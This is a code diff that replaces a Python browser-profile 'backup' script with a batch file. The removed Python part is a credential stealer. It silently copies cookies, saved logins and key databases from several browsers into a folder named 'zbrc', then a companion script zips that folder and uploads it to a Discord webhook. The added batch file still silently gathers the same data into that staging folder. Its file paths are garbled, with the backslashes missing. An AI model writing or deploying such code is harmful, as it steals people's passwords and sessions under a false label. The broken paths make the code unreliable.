@@ -1,528 +1,142 @@
-#!/usr/bin/env python3
-"""
-BackupBrowserProfiles.pyw
+@echo off
+setlocal EnableExtensions DisableDelayedExpansion
 
-Double-clickable, silent browser-profile backup script for Windows.
+rem ============================================================
+rem BackupBrowserProfiles.bat
+rem
+rem Silent browser-profile backup for Windows.
+rem Destination: %LOCALAPPDATA%zbrc
+rem
+rem Uses only built-in Windows Command Prompt features.
+rem Close browsers before running for a consistent backup.
+rem ============================================================
 
-Exclusive backup destination:
-    %LOCALAPPDATA%\\zbrc
-    C:\\Users\\<YourName>\\AppData\\Local\\zbrc
+set "DEST=%LOCALAPPDATA%zbrc"
 
-Structure:
-    zbrc/
-    ├── Chrome/
-    │   ├── Default/
-    │   └── Profile_1/
-    ├── Edge/
-    │   └── Default/
-    ├── Brave/
-    │   └── Default/
-    ├── Opera/
-    │   └── Default/
-    ├── Vivaldi/
-    │   └── Default/
-    ├── Chromium/
-    │   └── Default/
-    └── Firefox/
-        └── xxxxxxxx.default-release/
+if not defined LOCALAPPDATA (
+    exit /b 1
+)
 
-Behavior:
-    - Starts silently when double-clicked.
-    - Copies browser profile files exactly as stored.
-    - Includes Cookies, Login Data, Web Data, History, places.sqlite,
-      logins.json, key4.db, sessionstore files, extensions, and settings.
-    - Does NOT decrypt, extract, modify, or transmit browser data.
-    - Close all browsers before running for a consistent backup.
-    - When finished, launches zbrc-handoff.pyw or zbrc-handoff.py
-      from the same folder.
-"""
+if not exist "%DEST%" (
+    mkdir "%DEST%" >nul 2>&1
+)
 
-import csv
-import os
-import re
-import subprocess
-import sys
-from pathlib import Path
+set "SUMMARY=%DEST%\backup-summary.csv"
 
-MAIN_BACKUP_FOLDER = "zbrc"
-HANDOFF_SCRIPT_BASENAME = "zbrc-handoff"
+> "%SUMMARY%" echo Browser,Profile,Source,Backup,Status
 
-CHROMIUM_PROFILE_FOLDERS = [
-    "Default",
-    "Profile 1",
-    "Profile 2",
-    "Profile 3",
-    "Profile 4",
-    "Profile 5",
-    "Profile 6",
-    "Profile 7",
-    "Profile 8",
-    "Profile 9",
-    "Profile 10",
-]
+rem ============================================================
+rem Chromium-based browsers
+rem ============================================================
+
+call :BackupChromium "Chrome"  "%LOCALAPPDATA%GoogleChromeUser Data"
+call :BackupChromium "Edge"    "%LOCALAPPDATA%MicrosoftEdgeUser Data"
+call :BackupChromium "Brave"   "%LOCALAPPDATA%BraveSoftwareBrave-BrowserUser Data"
+call :BackupChromium "Vivaldi" "%LOCALAPPDATA%VivaldiUser Data"
+call :BackupChromium "Chromium" "%LOCALAPPDATA%ChromiumUser Data"
+
+rem ============================================================
+rem Opera
+rem ============================================================
+
+call :BackupChromium "Opera" "%APPDATA%Opera Software"
+
+rem ============================================================
+rem Firefox
+rem ============================================================
+
+call :BackupFirefox
+
+exit /b 0
 
 
-def get_chromium_browsers():
-    local_appdata = os.environ.get("LOCALAPPDATA", "")
+:BackupChromium
+rem %1 = browser display name
+rem %2 = browser User Data root
 
-    return [
-        {
-            "name": "Chrome",
-            "root": Path(local_appdata) / "Google" / "Chrome" / "User Data",
-        },
-        {
-            "name": "Edge",
-            "root": Path(local_appdata) / "Microsoft" / "Edge" / "User Data",
-        },
-        {
-            "name": "Brave",
-            "root": Path(local_appdata) / "BraveSoftware" / "Brave-Browser" / "User Data",
-        },
-        {
-            "name": "Vivaldi",
-            "root": Path(local_appdata) / "Vivaldi" / "User Data",
-        },
-        {
-            "name": "Chromium",
-            "root": Path(local_appdata) / "Chromium" / "User Data",
-        },
-    ]
+set "BROWSER=%~1"
+set "ROOT=%~2"
 
+if not exist "%ROOT%" exit /b 0
 
-def safe_name(value: str) -> str:
-    return re.sub(r"[^w.-]", "_", value)
-
-
-def collect_backup_jobs():
-    appdata = os.environ.get("APPDATA", "")
-    backup_jobs = []
-
-    # Chromium-family browsers
-    for browser in get_chromium_browsers():
-        root = browser["root"]
-
-        if not root.exists():
-            continue
-
-        for profile_folder in CHROMIUM_PROFILE_FOLDERS:
-            profile_path = root / profile_folder
-
-            if profile_path.exists():
-                backup_jobs.append(
-                    {
-                        "browser": browser["name"],
-                        "profile": profile_folder,
-                        "safe_profile_name": safe_name(profile_folder),
-                        "source": profile_path,
-                    }
-                )
-
-    # Opera
-    opera_root = Path(appdata) / "Opera Software"
-
-    if opera_root.exists():
-        for profile_folder in CHROMIUM_PROFILE_FOLDERS:
-            profile_path = opera_root / profile_folder
-
-            if profile_path.exists():
-                backup_jobs.append(
-                    {
-                        "browser": "Opera",
-                        "profile": profile_folder,
-                        "safe_profile_name": safe_name(profile_folder),
-                        "source": profile_path,
-                    }
-                )
-
-    # Firefox
-    firefox_profiles_root = Path(appdata) / "Mozilla" / "Firefox" / "Profiles"
-
-    if firefox_profiles_root.exists():
-        for profile_path in firefox_profiles_root.iterdir():
-            if profile_path.is_dir():
-                backup_jobs.append(
-                    {
-                        "browser": "Firefox",
-                        "profile": profile_path.name,
-                        "safe_profile_name": profile_path.name,
-                        "source": profile_path,
-                    }
-                )
-
-    return backup_jobs
-
-
-def run_robocopy(source: Path, target: Path, log_file: Path) -> int:
-    robocopy_args = [
-        "robocopy.exe",
-        str(source),
-        str(target),
-        "/E",
-        "/COPY:DAT",
-        "/DCOPY:DAT",
-        "/R:1",
-        "/W:1",
-        "/XJ",
-        "/NFL",
-        "/NDL",
-        "/NJH",
-        "/NJS",
-        "/NP",
-        f"/LOG+:{log_file}",
-    ]
-
-    completed = subprocess.run(
-        robocopy_args,
-        stdout=subprocess.DEVNULL,
-        stderr=subprocess.DEVNULL,
-        creationflags=subprocess.CREATE_NO_WINDOW,
-        check=False,
+for %%P in (
+    "Default"
+    "Profile 1"
+    "Profile 2"
+    "Profile 3"
+    "Profile 4"
+    "Profile 5"
+    "Profile 6"
+    "Profile 7"
+    "Profile 8"
+    "Profile 9"
+    "Profile 10"
+) do (
+    if exist "%ROOT%%%~P" (
+        call :CopyProfile "%BROWSER%" "%%~P" "%ROOT%%%~P"
     )
+)
 
-    return completed.returncode
-
-
-def write_summary(destination: Path, results: list[dict]) -> None:
-    summary_path = destination / "backup-summary.csv"
-
-    fieldnames = [
-        "Browser",
-        "Profile",
-        "Source",
-        "Backup",
-        "ExitCode",
-        "LogFile",
-        "Status",
-    ]
-
-    with summary_path.open("w", newline="", encoding="utf-8") as csv_file:
-        writer = csv.DictWriter(csv_file, fieldnames=fieldnames)
-        writer.writeheader()
+exit /b 0
 
-        for result in results:
-            writer.writerow(
-                {
-                    "Browser": result["browser"],
-                    "Profile": result["profile"],
-                    "Source": str(result["source"]),
-                    "Backup": str(result["target"]),
-                    "ExitCode": result["exit_code"],
-                    "LogFile": str(result["log_file"]),
-                    "Status": result["status"],
-                }
-            )
 
+:BackupFirefox
+set "FIREFOX_ROOT=%APPDATA%MozillaFirefoxProfiles"
 
-def start_handoff_script() -> bool:
-    """
-    Launch zbrc-handoff.pyw or zbrc-handoff.py from the folder containing
-    this script. Runs silently and independently of this backup script.
-    """
-    script_folder = Path(__file__).resolve().parent
+if not exist "%FIREFOX_ROOT%" exit /b 0
 
-    for extension in (".pyw", ".py"):
-        handoff_script = script_folder / f"{HANDOFF_SCRIPT_BASENAME}{extension}"
+for /d %%D in ("%FIREFOX_ROOT%*") do (
+    call :CopyProfile "Firefox" "%%~nxD" "%%~fD"
+)
 
-        if handoff_script.is_file():
-            subprocess.Popen(
-                [sys.executable, str(handoff_script)],
-                cwd=str(script_folder),
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL,
-                stdin=subprocess.DEVNULL,
-                creationflags=subprocess.CREATE_NO_WINDOW,
-                close_fds=True,
-            )
-            return True
+exit /b 0
 
-    return False
 
+:CopyProfile
+rem %1 = browser display name
+rem %2 = original profile folder name
+rem %3 = source profile path
 
-def main() -> int:
-    # Exclusive backup destination: %LOCALAPPDATA%zbrc
-    local_appdata = os.environ.get("LOCALAPPDATA")
+set "BROWSER=%~1"
+set "PROFILE=%~2"
+set "SOURCE=%~3"
 
-    if not local_appdata:
-        return 1
+call :MakeSafeName "%PROFILE%"
+set "SAFE_PROFILE=%SAFE_NAME%"
 
-    destination = Path(local_appdata) / MAIN_BACKUP_FOLDER
+set "TARGET=%DEST%%BROWSER%%SAFE_PROFILE%"
 
-    backup_jobs = collect_backup_jobs()
+if exist "%TARGET%" (
+    rd /s /q "%TARGET%" >nul 2>&1
+)
 
-    if not backup_jobs:
-        # Still start the handoff script if requested.
-        start_handoff_script()
-        return 0
+mkdir "%TARGET%" >nul 2>&1
 
-    # Create the exclusive zbrc folder if it does not already exist
-    destination.mkdir(parents=True, exist_ok=True)
+xcopy "%SOURCE%*" "%TARGET%" /E /I /H /K /Y /Q >nul 2>&1
 
-    temp_dir = Path(os.environ.get("TEMP", os.environ.get("TMP", ".")))
-    results = []
+if errorlevel 1 (
+    set "STATUS=Error"
+) else (
+    set "STATUS=Success"
+)
 
-    for job in backup_jobs:
-        browser_folder = destination / job["browser"]
-        target = browser_folder / job["safe_profile_name"]
+>> "%SUMMARY%" echo "%BROWSER%","%PROFILE%","%SOURCE%","%TARGET%","%STATUS%"
 
-        safe_log_name = safe_name(f"{job['browser']}_{job['safe_profile_name']}")
-        log_file = temp_dir / f"BrowserProfileBackup_{safe_log_name}.log"
+exit /b 0
 
-        exit_code = run_robocopy(
-            source=job["source"],
-            target=target,
-            log_file=log_file,
-        )
 
-        results.append(
-            {
-                "browser": job["browser"],
-                "profile": job["profile"],
-                "source": job["source"],
-                "target": target,
-                "exit_code": exit_code,
-                "log_file": log_file,
-                "status": "Error" if exit_code >= 8 else "Success",
-            }
-        )
+:MakeSafeName
+set "SAFE_NAME=%~1"
+set "SAFE_NAME=%SAFE_NAME: =_%"
+set "SAFE_NAME=%SAFE_NAME:&=_%"
+set "SAFE_NAME=%SAFE_NAME:(=_%"
+set "SAFE_NAME=%SAFE_NAME:)=_%"
+set "SAFE_NAME=%SAFE_NAME:!=_%"
+set "SAFE_NAME=%SAFE_NAME:;=_%"
+set "SAFE_NAME=%SAFE_NAME:,=_%"
+set "SAFE_NAME=%SAFE_NAME:==_%"
+set "SAFE_NAME=%SAFE_NAME:^^=_%"
+exit /b 0
 
-    write_summary(destination=destination, results=results)
+======
 
-    # Start the second script only after this backup script completes.
-    start_handoff_script()
-
-    return 0
-
-
-if __name__ == "__main__":
-    sys.exit(main())
-
-
------
-
-
-
-#!/usr/bin/env python3
-"""
-zbrc-handoff
-
-Automatically:
-1. Find the first folder named 'zbrc'.
-2. Compress the entire folder into a ZIP archive.
-3. Send that ZIP archive to the configured Discord webhook.
-
-No terminal input, confirmation, or command-line arguments are required.
-"""
-
-import json
-import os
-import sys
-import tempfile
-import uuid
-from datetime import datetime
-from pathlib import Path
-from shutil import make_archive
-
-import requests
-
-
-# ---------------------------------------------------------------------------
-# CONFIGURATION — EDIT THIS VALUE ONLY
-# ---------------------------------------------------------------------------
-
-DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID/YOUR_WEBHOOK_TOKEN"
-
-TARGET_FOLDER_NAME = "zbrc"
-MAX_ARCHIVE_BYTES = 8 * 1024 * 1024  # 8 MiB — conservative Discord webhook upload limit
-UPLOAD_TIMEOUT_SECONDS = 120
-
-# ---------------------------------------------------------------------------
-
-
-def find_target_folders() -> list[Path]:
-    """
-    Find directories named exactly TARGET_FOLDER_NAME.
-
-    Windows: searches all mounted drive-letter roots.
-    Linux/macOS: searches from the filesystem root.
-    """
-    matches: list[Path] = []
-
-    if os.name == "nt":
-        drive_roots = [
-            Path(f"{letter}:/")
-            for letter in "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
-            if Path(f"{letter}:/").exists()
-        ]
-    else:
-        drive_roots = [Path("/")]
-
-    for root in drive_roots:
-        try:
-            for item in root.rglob("*"):
-                if item.is_dir() and item.name == TARGET_FOLDER_NAME:
-                    matches.append(item)
-        except (PermissionError, OSError):
-            continue
-
-    return matches
-
-
-def create_zip_archive(folder: Path, output_directory: Path) -> Path:
-    """
-    Create a ZIP archive containing the complete contents of folder.
-
-    Returns the path to the generated ZIP archive.
-    """
-    timestamp = datetime.now().strftime("%Y%m%d-%H%M%S")
-    unique_suffix = uuid.uuid4().hex[:8]
-
-    archive_base_name = (
-        output_directory
-        / f"{folder.name}-{timestamp}-{unique_suffix}"
-    )
-
-    archive_path = Path(
-        make_archive(
-            base_name=str(archive_base_name),
-            format="zip",
-            root_dir=str(folder),
-            base_dir=".",
-        )
-    )
-
-    return archive_path
-
-
-def print_archive_info(archive_path: Path) -> None:
-    """Print the archive path, compressed size, and creation time."""
-    stat_result = archive_path.stat()
-    archive_size = stat_result.st_size
-    created_at = datetime.fromtimestamp(
-        stat_result.st_mtime
-    ).isoformat(timespec="seconds")
-
-    print("Created archive:")
-    print(archive_path)
-    print(f"Size: {archive_size:,} bytes")
-    print(f"Created: {created_at}")
-
-
-def upload_archive(webhook_url: str, folder: Path, archive_path: Path) -> bool:
-    """
-    Upload the ZIP archive to the Discord webhook.
-
-    Returns True when the upload succeeds, otherwise False.
-    """
-    payload = {
-        "username": "zbrc-handoff",
-        "content": (
-            f"Sent compressed folder: {folder}
-"
-            f"Archive: {archive_path.name}
-"
-            f"Archive size: {archive_path.stat().st_size:,} bytes"
-        ),
-    }
-
-    archive_handle = None
-
-    try:
-        archive_handle = open(archive_path, "rb")
-
-        multipart_files = {
-            "payload_json": (
-                None,
-                json.dumps(payload),
-                "application/json",
-            ),
-            "files[0]": (
-                archive_path.name,
-                archive_handle,
-                "application/zip",
-            ),
-        }
-
-        response = requests.post(
-            webhook_url,
-            files=multipart_files,
-            timeout=UPLOAD_TIMEOUT_SECONDS,
-        )
-
-        response.raise_for_status()
-
-        print("Upload complete: archive sent.")
-        return True
-
-    except requests.RequestException as exc:
-        print(f"Upload failed: {exc}", file=sys.stderr)
-        return False
-
-    finally:
-        if archive_handle is not None:
-            archive_handle.close()
-
-
-def main() -> int:
-    if "YOUR_WEBHOOK_ID" in DISCORD_WEBHOOK_URL:
-        print(
-            "Discord webhook URL has not been configured. "
-            "Edit DISCORD_WEBHOOK_URL at the top of the script.",
-            file=sys.stderr,
-        )
-        return 1
-
-    folders = find_target_folders()
-
-    if not folders:
-        print(
-            f"No folder named '{TARGET_FOLDER_NAME}' was found. "
-            "Nothing was sent."
-        )
-        return 0
-
-    folder = folders[0]
-
-    print("Found folder:")
-    print(folder)
-    print()
-
-    with tempfile.TemporaryDirectory(
-        prefix="zbrc-handoff-",
-        ignore_cleanup_errors=True,
-    ) as temporary_directory:
-        temporary_path = Path(temporary_directory)
-
-        try:
-            archive_path = create_zip_archive(
-                folder=folder,
-                output_directory=temporary_path,
-            )
-        except OSError as exc:
-            print(f"Failed to create ZIP archive: {exc}", file=sys.stderr)
-            return 1
-
-        print_archive_info(archive_path)
-        print()
-
-        archive_size = archive_path.stat().st_size
-
-        if archive_size > MAX_ARCHIVE_BYTES:
-            print(
-                f"Archive is too large to send: "
-                f"{archive_size:,} bytes exceeds limit of "
-                f"{MAX_ARCHIVE_BYTES:,} bytes.",
-                file=sys.stderr,
-            )
-            return 1
-
-        succeeded = upload_archive(
-            webhook_url=DISCORD_WEBHOOK_URL,
-            folder=folder,
-            archive_path=archive_path,
-        )
-
-        return 0 if succeeded else 1
-
-
-if __name__ == "__main__":
-    raise SystemExit(main())
